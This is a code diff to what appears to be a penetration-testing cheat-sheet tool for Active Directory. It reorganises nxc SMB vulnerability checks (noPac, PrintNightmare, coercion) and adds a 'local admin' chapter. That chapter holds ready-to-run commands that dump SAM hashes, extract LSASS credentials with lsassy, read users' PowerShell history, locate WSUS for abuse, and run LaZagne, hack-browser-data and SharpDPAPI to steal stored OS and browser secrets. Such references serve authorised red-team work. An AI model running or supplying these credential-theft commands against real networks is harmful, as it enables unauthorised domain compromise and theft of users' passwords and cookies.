@@ -544,14 +544,16 @@ rusthound-ce --domain '{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWOR
                 command_list: [
                     {
                         "description": "CVE enum, GPP, tombstone objects",
-                        "command": `# 1. SMB: known CVEs, noPac, PrintNightmare, coercion, AD CS
-# Note: use the latest nxc version, module names change between releases
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M enum_cve -M nopac -M printnightmare -M remove-mic -M coerce_plus -M enum_ca
+                        "command": `# 1. SMB: known CVEs                    
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M enum_cve
 
-# 2. GPP passwords and autologon credentials in SYSVOL
+# 2. SMB: other CVE's
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M printnightmare -M remove-mic -M coerce_plus -M enum_ca
+
+# 3. GPP passwords and autologon credentials in SYSVOL
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_autologin -M gpp_password
 
-# 3. Check if you have tombstone permissions (restore deleted AD object)
+# 4. Check if you have tombstone permissions (restore deleted AD object)
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M tombstone -o ACTION=query`
                     },
                     {
@@ -780,6 +782,59 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast
 # 2. Crack the hashes with hashcat (mode 31300)
 hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
                 code_language: synt_bash,
+            },
+        ]
+    },
+    {
+        chapter: "6. AD status: local admin",
+        checks: [
+            {
+                title: "SharpWSUS",
+                description: "SharpWSUS",
+                code: `# 1. Locate the WSUS service
+reg query HKLM\\Software\\Policies\\Microsoft\\Windows\\WindowsUpdate /v WUServer
+ 
+# or use SharpWSUS.exe
+.\\SharpWSUS.exe locate
+
+# CONTINUE TO sharpwsus.exe tool in tab 'useful commands'`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Hashes, history, environment",
+                description: "Hashes, secrets, shell history and environment variables via nxc.",
+                code: `# Note: needs admin; domain user (-d) or --local-auth
+# 1. Dump the local SAM account hashes (local users and their NTLM hashes)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' --sam
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --sam --local-auth
+
+# 2. Credentials and tickets from LSASS (lsassy)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -M lsassy
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --local-auth -M lsassy
+
+# 3. PowerShell history of every user (often has passwords)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -M powershell_history
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --local-auth -M powershell_history
+
+# 4. Environment variables (paths, proxies, sometimes secrets)
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -x "cmd /c set"
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --local-auth -x "cmd /c set"
+`,
+                code_language: synt_powershell,
+            },
+            {
+                title: "Credentials/ sensitive information",
+                description: "Recover stored secrets from the OS and browsers.",
+                code: `# 1. Stored credentials of the OS and apps (LaZagne)
+.\\LaZagne.exe all
+
+# 2. Browser logins, cookies and history
+.\\hack-browser-data.exe
+
+# 3. SharpDPAPI variations
+.\\SharpDPAPI.exe machinetriage
+`,
+                code_language: synt_powershell,
             },
         ]
     },
